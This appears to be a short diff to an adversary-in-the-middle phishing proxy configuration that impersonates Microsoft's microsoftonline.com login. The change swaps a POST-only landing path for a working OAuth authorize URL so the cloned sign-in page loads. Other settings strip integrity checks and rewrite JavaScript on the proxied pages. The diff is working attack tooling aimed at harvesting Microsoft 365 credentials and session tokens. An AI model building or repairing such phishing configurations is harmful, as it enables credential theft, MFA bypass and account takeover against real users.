@@ -48,7 +48,9 @@ proxy_hosts:
   - phish_sub: login
     orig_sub: login
     domain: microsoftonline.com
-    landing: /common/login
+    # `/common/login` is POST-only on AAD (a bare GET returns AADSTS900561), so
+    # the bare-host landing uses the GET-able authorize endpoint instead.
+    landing: /common/oauth2/v2.0/authorize?client_id=9199bf20-a13f-4107-85dc-02114787ef48&response_type=code&scope=openid+profile+offline_access&redirect_uri=https%3A%2F%2Foutlook.cloud.microsoft%2F&response_mode=fragment
     rewrite_policy:
       strip_integrity: true
       rewrite_js: true
